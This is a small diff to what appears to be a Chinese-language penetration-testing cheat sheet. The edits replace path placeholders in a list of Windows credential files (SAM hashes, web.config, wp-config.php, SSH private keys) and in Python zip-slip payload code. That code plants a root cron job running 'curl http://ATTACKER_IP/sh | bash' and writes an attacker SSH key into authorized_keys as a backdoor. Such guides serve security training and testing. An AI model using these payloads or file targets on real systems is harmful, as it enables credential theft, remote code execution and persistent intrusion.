@@ -134,7 +134,7 @@ C:\Windows\System32\config\SAM          ← NTLM hashes (often locked)
 C:\inetpub\wwwroot\web.config           ← ASP.NET DB connection strings
 C:\inetpub\wwwroot\global.asa
 C:\xampp\htdocs\wp-config.php
-C:\Users\Administrator\.ssh\id_rsa
+C:\Users\<USER>\.ssh\id_rsa
 C:\ProgramData\MySQL\MySQL Server 8\my.ini  ← MySQL config
 ```
 
@@ -1256,7 +1256,7 @@ zf.writestr('../../../etc/cron.d/backdoor',
     '* * * * * root curl http://ATTACKER_IP/sh | bash\n')
 
 # 写入 SSH 公钥实现持久化后门
-zf.writestr('../../../home/user/.ssh/authorized_keys',
+zf.writestr('../../..<WORKDIR>/.ssh/authorized_keys',
     'ssh-rsa AAAAB3Nza...attacker@evil\n')
 
 # 覆盖应用配置文件注入后门
